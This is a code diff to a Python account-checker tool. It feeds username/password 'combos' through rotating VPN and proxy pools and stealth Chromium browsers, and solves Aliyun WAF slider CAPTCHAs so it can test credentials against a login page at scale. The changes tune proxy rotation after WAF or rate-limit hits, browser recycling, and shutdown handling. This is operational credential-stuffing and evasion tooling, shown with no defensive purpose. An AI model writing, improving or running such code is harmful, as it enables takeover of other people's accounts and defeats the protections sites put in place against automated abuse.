                 and (browser_state.get('force_recycle') or (stats['checked'] - browser_state.get('born_chk', 0)) >= _recycle_chk)
                 and (not wave_limit or _checked_plus_pending() < wave_limit - 15)
             ):
+                was_forced = bool(browser_state.get('force_recycle'))
                 browser_state['recycling'] = True
                 browser_state['gate'].clear()
-                t_lk = time.monotonic()
-                try:
-                    await asyncio.wait_for(browser_state['zero_evt'].wait(), timeout=8.0)
-                except Exception:
-                    pass
-                _PERF.record_stall('lock', time.monotonic() - t_lk)
                 did_recycle = False
                 try:
+                    t_lk = time.monotonic()
+                    try:
+                        await asyncio.wait_for(browser_state['zero_evt'].wait(), timeout=(20.0 if was_forced else 8.0))
+                    except asyncio.TimeoutError:
+                        pass
+                    _PERF.record_stall('lock', time.monotonic() - t_lk)
                     if browser_state['active'] == 0:
                         dbg("Periodic Chromium recycle (clean memory/speed reset)...")
                         new_b = await ensure_browser(force_relaunch=True)
                         cur_browser = new_b
                         did_recycle = True
+                except asyncio.CancelledError:
+                    raise
                 except Exception:
                     pass
                 finally:
-                    browser_state['force_recycle'] = False
+                    browser_state['force_recycle'] = False if (did_recycle or not was_forced) else True
                     if did_recycle:
                         browser_state['born_ctx'] = stats['proxy_ctx']
                         browser_state['born_chk'] = stats['checked']
@@ -5184,14 +5301,15 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         _cands.append((_ci, cand, pk))
                 if _cands:
                     _pref = [x for x in _cands if not (prev_pk and (rotate_ip or attempt > 1) and x[2] == prev_pk)] or _cands
-                    _sel = min(_pref, key=lambda x: (_PROXY_LOAD.get(x[1].get('server', ''), 0), _PROXY_FAILS.get(x[2], 0)))
+                    _sel = min(_pref, key=lambda x: (_PROXY_LOAD.get(x[2], 0), _PROXY_FAILS.get(x[2], 0)))
                     pool_idx, picked = _sel[0], _sel[1]
                 if picked is None:
                     for _pk_clr in [k for k in list(_PROXY_FAILS) if k[0] not in _rot_set and k not in _rot_set and k[0] not in _dead_set and k not in _dead_set]:
-                        _PROXY_FAILS.pop(_pk_clr, None)
-                    _wait_end = time.monotonic() + 18.0
-                    while time.monotonic() < _wait_end and not _VPNPOOL_CFG.get('api_lease_dead') and all(_is_dead(c) or _is_rot(c) for c in pool):
-                        await asyncio.sleep(0.5)
+                        _PROXY_FAILS[_pk_clr] = min(_PROXY_FAILS.get(_pk_clr, 0), 2)
+                    if any(_is_rot(c) for c in pool):
+                        _wait_end = time.monotonic() + 18.0
+                        while time.monotonic() < _wait_end and not _VPNPOOL_CFG.get('api_lease_dead') and all(_is_dead(c) or _is_rot(c) for c in pool):
+                            await asyncio.sleep(0.5)
                     if _VPNPOOL_CFG.get('api_lease_dead'):
                         return False
                     _cands2 = []
@@ -5203,21 +5321,22 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             _cands2.append((_ci, cand, pk))
                     if _cands2:
                         _pref2 = [x for x in _cands2 if not (prev_pk and (rotate_ip or attempt > 1) and x[2] == prev_pk)] or _cands2
-                        _sel2 = min(_pref2, key=lambda x: (_PROXY_LOAD.get(x[1].get('server', ''), 0), _PROXY_FAILS.get(x[2], 0)))
+                        _sel2 = min(_pref2, key=lambda x: (_PROXY_LOAD.get(x[2], 0), _PROXY_FAILS.get(x[2], 0)))
                         pool_idx, picked = _sel2[0], _sel2[1]
                 if picked is None:
                     _alive_cands = [(i_a, c_a) for i_a, c_a in enumerate(pool) if not _is_dead(c_a) and not _is_rot(c_a)]
                     if _VPNPOOL_CFG.get('api_lease_dead') or not _alive_cands:
                         _last_ctx_err = 'lease_dead' if _VPNPOOL_CFG.get('api_lease_dead') else 'all_proxies_rotating_or_dead'
-                        if attempt < max_attempts and not _VPNPOOL_CFG.get('api_lease_dead') and any(not _is_dead(c_a) for c_a in pool):
+                        if attempt < max_attempts and not _VPNPOOL_CFG.get('api_lease_dead') and any(_is_rot(c_a) for c_a in pool):
                             await asyncio.sleep(1.5)
                             continue
                         return False
                     pool_idx, picked = _alive_cands[0]
                 cur_proxy_info = picked
-                held_proxy_srv = cur_proxy_info.get('server', '') if cur_proxy_info else ''
+                held_proxy_srv = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', '') or '') if cur_proxy_info else ''
                 if held_proxy_srv:
                     _PROXY_LOAD[held_proxy_srv] = _PROXY_LOAD.get(held_proxy_srv, 0) + 1
+                    _PROXY_LOAD[held_proxy_srv[0]] = _PROXY_LOAD.get(held_proxy_srv[0], 0) + 1
             b = None
             try:
                 if browser_state is not None and not browser_state['gate'].is_set():
@@ -5270,7 +5389,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         try:
                             leaked = fut.result()
                             if leaked is not None:
-                                asyncio.create_task(leaked.close())
+                                _track_bg_task(leaked.close())
                         except BaseException:
                             pass
                     if _ctx_task.done():
@@ -5319,12 +5438,15 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     await _close_ctx()
                     if browser_state is not None:
                         browser_state['gate'].clear()
-                        try:
-                            await asyncio.wait_for(browser_state['zero_evt'].wait(), timeout=5.0)
-                        except Exception:
-                            pass
                     try:
+                        if browser_state is not None:
+                            try:
+                                await asyncio.wait_for(browser_state['zero_evt'].wait(), timeout=5.0)
+                            except asyncio.TimeoutError:
+                                pass
                         cur_browser = await ensure_browser(force_relaunch=True, stale_browser=b)
+                    except asyncio.CancelledError:
+                        raise
                     except Exception:
                         pass
                     finally:
@@ -5363,9 +5485,19 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             await p0.wait_for_selector('input[type="password"], #aliyunCaptcha-sliding-slider, .btn_slide, #waf_nc_block', timeout=8000)
         except Exception:
             pass
+        has_pwd = False
         try:
-            await p0.wait_for_selector('input[type="password"]', timeout=400)
+            has_pwd = await p0.evaluate("""() => {
+                const inp = document.querySelector('input[type="password"]');
+                if (!inp) return false;
+                const cs = getComputedStyle(inp);
+                const sl = document.querySelector('#aliyunCaptcha-sliding-slider, .btn_slide, #waf_nc_block, #WAF_NC_WRAPPER');
+                const slVis = sl && sl.getBoundingClientRect().width > 0 && getComputedStyle(sl).display !== 'none' && getComputedStyle(sl).visibility !== 'hidden';
+                return inp.getBoundingClientRect().width > 0 && cs.display !== 'none' && cs.visibility !== 'hidden' && !slVis;
+            }""")
         except Exception:
+            has_pwd = False
+        if not has_pwd:
             _use_lk, _use_bf = _needs_browser_drag_lock(shared_browser, n_tabs)
             if not await solve_waf(p0, ctx, drag_lock=(_mlk if _use_lk else None), bring_front=_use_bf):
                 _last_ctx_err = 'solve_waf_false'
@@ -5773,14 +5905,17 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                         do_relaunch = False
                                 if do_relaunch:
                                     try:
+                                        async with ctx_cond:
+                                            if inflight_tabs > 0:
+                                                with contextlib.suppress(asyncio.TimeoutError, Exception):
+                                                    await asyncio.wait_for(ctx_cond.wait_for(lambda: inflight_tabs == 0), timeout=8.0)
                                         await _close_ctx()
                                         if browser_state is not None:
                                             browser_state['gate'].clear()
-                                            try:
-                                                await asyncio.wait_for(browser_state['zero_evt'].wait(), timeout=5.0)
-                                            except Exception:
-                                                pass
                                         try:
+                                            if browser_state is not None:
+                                                with contextlib.suppress(asyncio.TimeoutError, Exception):
+                                                    await asyncio.wait_for(browser_state['zero_evt'].wait(), timeout=5.0)
                                             cur_browser = await ensure_browser(force_relaunch=True, stale_browser=cur_browser)
                                         finally:
                                             if browser_state is not None:
@@ -5866,9 +6001,9 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             await vpn_coord.on_waf_or_rate(seen_vpn_ep, kind or err_msg, browser_state, stats)
                         if cur_proxy_info and not res_data.get('proxy_407'):
                             pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', ''))
-                            _bump = 1 if err_msg == 'timeout_waiting_response' else 2
+                            _bump = 2 if err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED') else 1
                             _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + _bump
-                            _rot_thr = 4 if err_msg == 'timeout_waiting_response' else 3
+                            _rot_thr = 3 if _bump >= 2 else 4
                             if _PROXY_FAILS[pk] >= _rot_thr:
                                 _maybe_rotate_vpnpool_slot(cur_proxy_info)
                         if not await _recover_ctx(my_gen, 'rotate'):
@@ -5950,19 +6085,27 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
 
 # ── Interactive CLI Menu (checker.js style) ──────────────────────────────────
 def ask(label: str, default: str = '') -> str:
+    global _IN_SYNC_PROMPT
     d = f" {c(GRAY)}[{default}]{W}" if default else ''
+    _IN_SYNC_PROMPT = True
     try:
         v = input(f"  {c(CYAN)}{S_ASK}{W} {label}{d} {c(GRAY)}{S_YN}{W} ").strip().strip('"').strip("'")
     except EOFError:
         v = ''
+    finally:
+        _IN_SYNC_PROMPT = False
     return v or default
 
 def ask_yn(label: str, default: str = 'y') -> bool:
+    global _IN_SYNC_PROMPT
     while True:
+        _IN_SYNC_PROMPT = True
         try:
             r = input(f"  {c(CYAN)}{S_YN}{W} {label} {c(GRAY)}(y/n){W}  {c(PURPLE)}{S_YN}{W} ").strip().lower()
         except EOFError:
             r = ''
+        finally:
+            _IN_SYNC_PROMPT = False
         if not r:
             return default in ('y', 'yes')
         if r in ('y', 'yes'):
@@ -7024,7 +7167,6 @@ async def async_main():
     def _flush_status_json():
         if _status_json_path:
             try:
-                os.makedirs(os.path.dirname(_status_json_path), exist_ok=True)
                 _write_json_atomic(
                     _status_json_path,
                     _build_status_snapshot(
@@ -7348,7 +7490,7 @@ async def async_main():
             spawn_w, hw_info.get('avail_mb', 0.0), bool(hw_info.get('no_swap', False))
         )
         num_browsers = max(1, min(num_browsers, spawn_w))
-        if _PLAT['is_termux_native'] or _USING_STEALTH_PATCH:
+        if _PLAT['is_termux_native']:
             num_browsers = 1
         while len(browser_slots) < num_browsers:
             browser_slots.append({'browser': None, 'lock': asyncio.Lock(), 'state': _new_bstate()})
@@ -7452,76 +7594,83 @@ async def async_main():
         async def _tui_heartbeat():
             nonlocal _last_heal_info, _hb_rot_task
             while True:
-                await asyncio.sleep(2.0)
-                if _TUI_ACTIVE:
-                    render_dashboard(force=True)
-                if _rotate_trig_path and os.path.exists(_rotate_trig_path):
-                    try:
-                        os.remove(_rotate_trig_path)
-                    except OSError:
-                        pass
-                    _remote_rotate_flag[0] = True
-                if _remote_rotate_flag[0]:
-                    if vpn_coord is not None and not vpn_coord.rotating:
-                        _remote_rotate_flag[0] = False
-                        if len(vpn_coord.ovpn_files) > 1 or vpn_coord.vpn_cmd:
-                            if _hb_rot_task is None or _hb_rot_task.done():
-                                _hb_rot_task = asyncio.create_task(_hb_run_vpn_rot("remote:rotate"))
-                    elif vpn_coord is None and (_VPNPOOL_CFG.get('api_lease_id') or _VPNPOOL_CFG.get('started')) and live_pool:
-                        _remote_rotate_flag[0] = False
-                        for _px in list(live_pool):
-                            _maybe_rotate_vpnpool_slot(_px)
-                _flush_status_json()
-                if stats.get('status') != 'RUNNING' or combo_q.pending <= 0:
-                    continue
-                if vpn_coord is not None and (vpn_coord.ovpn_failed or vpn_coord.rotating):
-                    continue
-                _hw_now = _detect_vps_hw()
-                avail_mb = _hw_now.get('avail_mb', 0.0)
-                _ram_floor = 450.0 if _hw_now.get('no_swap') else 360.0
-                can_rot = vpn_coord is not None and (len(vpn_coord.ovpn_files) > 1 or bool(vpn_coord.vpn_cmd))
-                ctx_age = stats['checked'] - min(sl['state'].get('born_chk', 0) for sl in browser_slots)
-                any_recycling = any(sl['state'].get('recycling', False) for sl in browser_slots)
-                act, info = _PERF.decide_action(avail_mb, can_rot, ctx_age, any_recycling, ram_floor_mb=_ram_floor)
-                if act == 'NONE':
-                    continue
-                _PERF.last_action_t = time.monotonic()
-                if act == 'SCALE_UP':
-                    new_w = int(info.get('new_w', _PERF.target_workers))
-                    old_w = _PERF.target_workers
-                    why = info.get('reason', f"{info.get('cur_r', 0.0):.1f}/s")
-                    tag_n = f"{new_w}/{_PERF.max_workers}w +"
-                    await _PERF.set_target_workers(new_w, tag_n)
-                    _last_heal_info = {'cause': act, 'action': f"{old_w}->{new_w}w ({why})", 'cur': round(float(info.get('cur_r', 0.0)), 2), 'peak': round(float(_PERF.session_peak), 2), 'at': time.time()}
-                    msg = f"SMART {old_w}->{new_w}w ({why})"
-                    _LIVE_LOGS.append(f" {c(CYAN)}*{W}  {c(CYAN)}{msg[:54]}{W}")
-                    if not _TUI_ACTIVE:
-                        p_out(f"  {c(CYAN)}[SMART] {msg}{W}")
-                elif act == 'RECYCLE_BROWSER':
-                    _PERF.last_heal_t = time.monotonic()
-                    _PERF.drop_since_t = 0.0
-                    _PERF.pause_until_t = time.monotonic() + 28.0
-                    h_cur, h_peak = info.get('cur_r', 0.0), info.get('peak_r', 0.0)
-                    _last_heal_info = {'cause': info.get('reason', 'LOCK'), 'action': 'recycle_browser', 'cur': round(h_cur, 2), 'peak': round(h_peak, 2), 'at': time.time()}
-                    _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}SMART HEAL: recycle browser ({h_cur:.2f} vs {h_peak:.2f}/s){W}")
-                    if not _TUI_ACTIVE:
-                        p_out(f"  {c(GOLD)}[SMART] {info.get('reason', 'LOCK')} -> recycle Chromium...{W}")
-                    for _sl in browser_slots:
-                        _sl['state']['force_recycle'] = True
-                elif act == 'ROTATE_VPN' and can_rot:
-                    _PERF.last_heal_t = time.monotonic()
-                    _PERF.drop_since_t = 0.0
-                    h_tag = info.get('tag', 'SLOW')
-                    _last_heal_info = {'cause': h_tag, 'action': 'rotate_vpn', 'cur': round(float(info.get('cur_r', 0.0)), 2), 'peak': round(float(_PERF.session_peak), 2), 'at': time.time()}
-                    _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}SMART VPN: {info.get('reason', h_tag)} -> rotating VPN{W}")
-                    if not _TUI_ACTIVE:
-                        p_out(f"  {c(GOLD)}[SMART] {info.get('reason', h_tag)} -> rotating VPN...{W}")
-                    if _hb_rot_task is None or _hb_rot_task.done():
-                        _hb_rot_task = asyncio.create_task(_hb_run_vpn_rot(f"slow:{h_tag.lower()}"))
+                try:
+                    await asyncio.sleep(2.0)
+                    if _TUI_ACTIVE:
+                        render_dashboard(force=True)
+                    if _rotate_trig_path and os.path.exists(_rotate_trig_path):
+                        try:
+                            os.remove(_rotate_trig_path)
+                        except OSError:
+                            pass
+                        _remote_rotate_flag[0] = True
+                    if _remote_rotate_flag[0]:
+                        if vpn_coord is not None and not vpn_coord.rotating:
+                            _remote_rotate_flag[0] = False
+                            if len(vpn_coord.ovpn_files) > 1 or vpn_coord.vpn_cmd:
+                                if _hb_rot_task is None or _hb_rot_task.done():
+                                    _hb_rot_task = asyncio.create_task(_hb_run_vpn_rot("remote:rotate"))
+                        elif vpn_coord is None and (_VPNPOOL_CFG.get('api_lease_id') or _VPNPOOL_CFG.get('started')) and live_pool:
+                            _remote_rotate_flag[0] = False
+                            for _idx_px, _px in enumerate(list(live_pool)):
+                                if _idx_px > 0 and (_idx_px % 4) == 0:
+                                    await asyncio.sleep(0.25)
+                                _maybe_rotate_vpnpool_slot(_px)
+                    _flush_status_json()
+                    if stats.get('status') != 'RUNNING' or combo_q.pending <= 0:
+                        continue
+                    if vpn_coord is not None and (vpn_coord.ovpn_failed or vpn_coord.rotating):
+                        continue
+                    _hw_now = _detect_vps_hw()
+                    avail_mb = _hw_now.get('avail_mb', 0.0)
+                    _ram_floor = 450.0 if _hw_now.get('no_swap') else 360.0
+                    can_rot = vpn_coord is not None and (len(vpn_coord.ovpn_files) > 1 or bool(vpn_coord.vpn_cmd))
+                    ctx_age = stats['checked'] - min(sl['state'].get('born_chk', 0) for sl in browser_slots)
+                    any_recycling = any(sl['state'].get('recycling', False) for sl in browser_slots)
+                    act, info = _PERF.decide_action(avail_mb, can_rot, ctx_age, any_recycling, ram_floor_mb=_ram_floor)
+                    if act == 'NONE':
+                        continue
+                    _PERF.last_action_t = time.monotonic()
+                    if act == 'SCALE_UP':
+                        new_w = int(info.get('new_w', _PERF.target_workers))
+                        old_w = _PERF.target_workers
+                        why = info.get('reason', f"{info.get('cur_r', 0.0):.1f}/s")
+                        tag_n = f"{new_w}/{_PERF.max_workers}w +"
+                        await _PERF.set_target_workers(new_w, tag_n)
+                        _last_heal_info = {'cause': act, 'action': f"{old_w}->{new_w}w ({why})", 'cur': round(float(info.get('cur_r', 0.0)), 2), 'peak': round(float(_PERF.session_peak), 2), 'at': time.time()}
+                        msg = f"SMART {old_w}->{new_w}w ({why})"
+                        _LIVE_LOGS.append(f" {c(CYAN)}*{W}  {c(CYAN)}{msg[:54]}{W}")
+                        if not _TUI_ACTIVE:
+                            p_out(f"  {c(CYAN)}[SMART] {msg}{W}")
+                    elif act == 'RECYCLE_BROWSER':
+                        _PERF.last_heal_t = time.monotonic()
+                        _PERF.drop_since_t = 0.0
+                        _PERF.pause_until_t = time.monotonic() + 28.0
+                        h_cur, h_peak = info.get('cur_r', 0.0), info.get('peak_r', 0.0)
+                        _last_heal_info = {'cause': info.get('reason', 'LOCK'), 'action': 'recycle_browser', 'cur': round(h_cur, 2), 'peak': round(h_peak, 2), 'at': time.time()}
+                        _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}SMART HEAL: recycle browser ({h_cur:.2f} vs {h_peak:.2f}/s){W}")
+                        if not _TUI_ACTIVE:
+                            p_out(f"  {c(GOLD)}[SMART] {info.get('reason', 'LOCK')} -> recycle Chromium...{W}")
+                        for _sl in browser_slots:
+                            _sl['state']['force_recycle'] = True
+                    elif act == 'ROTATE_VPN' and can_rot:
+                        _PERF.last_heal_t = time.monotonic()
+                        _PERF.drop_since_t = 0.0
+                        h_tag = info.get('tag', 'SLOW')
+                        _last_heal_info = {'cause': h_tag, 'action': 'rotate_vpn', 'cur': round(float(info.get('cur_r', 0.0)), 2), 'peak': round(float(_PERF.session_peak), 2), 'at': time.time()}
+                        _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}SMART VPN: {info.get('reason', h_tag)} -> rotating VPN{W}")
+                        if not _TUI_ACTIVE:
+                            p_out(f"  {c(GOLD)}[SMART] {info.get('reason', h_tag)} -> rotating VPN...{W}")
+                        if _hb_rot_task is None or _hb_rot_task.done():
+                            _hb_rot_task = asyncio.create_task(_hb_run_vpn_rot(f"slow:{h_tag.lower()}"))
+                except asyncio.CancelledError:
+                    raise
+                except Exception as _hb_ex:
+                    dbg(f"tui_heartbeat err: {_hb_ex}")
         _hb_task = asyncio.create_task(_tui_heartbeat())
         _lookup_workers_n = min(24, max(8, NUM_CONTEXTS * 2)) if ((INFO_OK and dm) or _induk_lookup_cfg()[0]) else 4
         lookup_tasks = [
-            asyncio.create_task(_valid_lookup_worker(valid_lookup_q, dm, wid=li))
+            asyncio.create_task(_valid_lookup_worker(valid_lookup_q, dm, wid=li, vpn_coord=vpn_coord))
             for li in range(_lookup_workers_n)
         ]
 
@@ -7529,6 +7678,9 @@ async def async_main():
         # pull combos concurrently (unlike a shared iterator/next()).
         for item in queue:
             combo_q.put_nowait(item)
+        combos.clear()
+        done_accounts.clear()
+        queue.clear()
 
         acct_retries = {}
 
@@ -7590,6 +7742,9 @@ async def async_main():
                 _PROXY_FAILS.clear()
                 _PROXY_WAF_STREAK.clear()
                 _PROXY_LOAD.clear()
+                _now_cd = time.monotonic()
+                for _ck in [k for k, v in _VPNPOOL_CFG['cooldown'].items() if v <= _now_cd]:
+                    _VPNPOOL_CFG['cooldown'].pop(_ck, None)
                 checked_before = stats['checked']
                 wave_limit = checked_before + WAVE_REFRESH_EVERY
                 num_workers = min(NUM_CONTEXTS, max(1, combo_q.pending))
@@ -7682,19 +7837,23 @@ async def async_main():
         _pending_w = [t for t in tasks if not t.done()]
         for t in _pending_w:
             t.cancel()
-        _lid_rel = _VPNPOOL_CFG.pop('api_lease_id', '')
-        _VPNPOOL_CFG['api_lease_id'] = ''
+        _lid_rel = _VPNPOOL_CFG.get('api_lease_id', '')
         if _lid_rel:
             _url_rel = _VPNPOOL_CFG.get('api_url', '')
             _tok_rel = _VPNPOOL_CFG.get('api_token', '')
-            _VPNPOOL_CFG['api_token'] = ''
-            _VPNPOOL_CFG['proxy_urls'].clear()
-            _LEASED_PROXIES_MEM.clear()
             if _url_rel:
                 try:
-                    await _gw_api_call(_url_rel, _tok_rel, 'POST', '/release', {'lease_id': _lid_rel}, timeout_s=4.0)
+                    _rc_rel, _ = await _gw_api_call(_url_rel, _tok_rel, 'POST', '/release', {'lease_id': _lid_rel}, timeout_s=4.0)
+                    if _rc_rel in (200, 404):
+                        _VPNPOOL_CFG['api_lease_id'] = ''
+                        _VPNPOOL_CFG['api_token'] = ''
                 except BaseException:
                     pass
+            else:
+                _VPNPOOL_CFG['api_lease_id'] = ''
+                _VPNPOOL_CFG['api_token'] = ''
+            _VPNPOOL_CFG['proxy_urls'].clear()
+            _LEASED_PROXIES_MEM.clear()
         if _pending_w:
             try:
                 await asyncio.wait_for(asyncio.gather(*_pending_w, return_exceptions=True), timeout=2.0)
@@ -7713,7 +7872,7 @@ async def async_main():
             except BaseException:
                 pass
         if lookup_tasks:
-            if not valid_lookup_q.empty() or stats.get('lookup_pending', 0) > 0:
+            if (not valid_lookup_q.empty() or stats.get('lookup_pending', 0) > 0) and not (vpn_coord and vpn_coord.ovpn_failed):
                 try:
                     await asyncio.wait_for(valid_lookup_q.join(), timeout=(2.0 if interrupted else 30.0))
                 except BaseException:
@@ -7781,6 +7940,18 @@ async def async_main():
             except Exception:
                 pass
             _lookup_exec = None
+        for _ex_attr in ('_GW_API_EXEC', '_GW_CTRL_EXEC'):
+            _ex_obj = globals().get(_ex_attr)
+            if _ex_obj is not None:
+                try:
+                    _ex_obj.shutdown(wait=False, cancel_futures=True)
+                except Exception:
+                    pass
+                globals()[_ex_attr] = None
+        for _bt in list(_BG_TASKS):
+            if not _bt.done():
+                _bt.cancel()
+        _BG_TASKS.clear()
         if _LICENSE_SESSION_ACTIVE:
             withdraw_cloak_license()
             p_out(f"{c(GRAY)}[*] CloakBrowser license key withdrawn from device ✓{W}")
@@ -7843,7 +8014,7 @@ def main():
     global _ACTIVE_MAIN_LOOP, _ACTIVE_MAIN_TASK
     try:
         asyncio.run(async_main())
-    except KeyboardInterrupt:
+    except (KeyboardInterrupt, asyncio.CancelledError):
         p_out(f"\n{Y}Program stopped.{W}")
     finally:
         _ACTIVE_MAIN_LOOP = None
